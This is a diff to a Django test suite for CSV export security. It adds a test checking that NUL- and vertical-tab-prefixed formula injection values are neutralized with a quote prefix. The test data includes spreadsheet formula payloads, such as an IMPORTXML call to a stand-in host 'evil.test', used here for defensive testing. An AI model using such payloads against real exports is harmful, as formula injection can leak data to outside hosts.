@@ -16,7 +16,7 @@ from apps.quality.models import (
     ValidationResult,
     ValidationRule,
 )
-from apps.quality.services.export_service import sanitize_csv_cell
+from apps.quality.services.export_service import _write_sanitized_row, sanitize_csv_cell
 
 
 class CSVExportSecurityTests(APITestCase):
@@ -95,7 +95,7 @@ class CSVExportSecurityTests(APITestCase):
             status=IntegrationExecution.Status.FAILED,
             started_at=timezone.now(),
             completed_at=timezone.now(),
-            error_message='  \x00=IMPORTXML("http://evil.test")',
+            error_message='  \x0b=IMPORTXML("http://evil.test")',
         )
         self.client.force_authenticate(user=self.user)
 
@@ -156,8 +156,26 @@ class CSVExportSecurityTests(APITestCase):
         self.assertEqual(exec_res.status_code, status.HTTP_200_OK)
         self.assertIn("executions_report.csv", exec_res["Content-Disposition"])
         exec_rows = list(csv.reader(io.StringIO(exec_res.content.decode("utf-8"))))
-        self.assertTrue(exec_rows[1][9].startswith("'  \x00=IMPORTXML"))
+        self.assertTrue(exec_rows[1][9].startswith("'  \x0b=IMPORTXML"))
 
         # 5. Unsupported report type preserves 404
         bad_res = self.client.get(reverse("report-export", args=["unknown"]))
         self.assertEqual(bad_res.status_code, status.HTTP_404_NOT_FOUND)
+
+    def test_nul_byte_csv_formula_neutralization_at_export_boundary(self):
+        # PostgreSQL TEXT/VARCHAR columns reject NUL (0x00) bytes, so verify
+        # NUL-prefixed formula neutralization directly at the CSV writer boundary.
+        buffer = io.StringIO()
+        writer = csv.writer(buffer)
+        _write_sanitized_row(
+            writer,
+            [
+                '  \x00=IMPORTXML("http://evil.test")',
+                "\x00+1",
+                "Safe status",
+            ],
+        )
+        rows = list(csv.reader(io.StringIO(buffer.getvalue())))
+        self.assertEqual(rows[0][0], '\'  \x00=IMPORTXML("http://evil.test")')
+        self.assertEqual(rows[0][1], "'\x00+1")
+        self.assertEqual(rows[0][2], "Safe status")
